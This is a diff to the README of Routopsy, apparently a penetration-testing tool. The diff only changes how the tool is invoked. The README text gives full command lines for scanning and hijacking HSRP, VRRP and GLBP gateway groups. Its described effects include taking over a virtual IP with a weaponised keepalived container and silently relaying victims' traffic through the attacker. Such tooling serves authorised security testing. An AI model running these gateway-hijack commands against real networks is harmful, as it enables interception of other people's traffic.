@@ -12,7 +12,7 @@ Identify vulnerable HSRP/VRRP/GLBP speakers. Set `--interface`, `--scan`, a
 `--count`, and `--protocol` (`hsrp`, `vrrp`, `glbp`, or any combination):
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol hsrp vrrp glbp --scan
+sudo -E uv run routopsy --interface eth0 --protocol hsrp vrrp glbp --scan
 ```
 
 An unauthenticated advertisement (HSRP with no/weak auth, VRRP `authtype none`,
@@ -33,7 +33,7 @@ Set `--interface`, `--attack`, `--target`, `--protocol hsrp`, and
 restores the original state once this many have been sent):
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol hsrp --attack --target <group-ip> --attack-count 100
+sudo -E uv run routopsy --interface eth0 --protocol hsrp --attack --target <group-ip> --attack-count 100
 ```
 
 After the attack the victims' default gateway points at the attacker (confirm
@@ -46,7 +46,7 @@ deploys a weaponised keepalived container that advertises a higher priority and
 takes over the virtual IP:
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol vrrp --attack --target <vrid-vip>
+sudo -E uv run routopsy --interface eth0 --protocol vrrp --attack --target <vrid-vip>
 ```
 
 ### GLBP
@@ -63,7 +63,7 @@ enables forwarding + SNAT, and points its own default route at the real gateway
 so the victim's traffic is transparently relayed:
 
 ```bash
-sudo .venv/bin/python main.py --interface eth0 --protocol glbp --attack --target <avg-ip> --attack-count 100
+sudo -E uv run routopsy --interface eth0 --protocol glbp --attack --target <avg-ip> --attack-count 100
 ```
 
 > GLBP is Cisco-proprietary and scapy has no GLBP layer, so Routopsy parses and
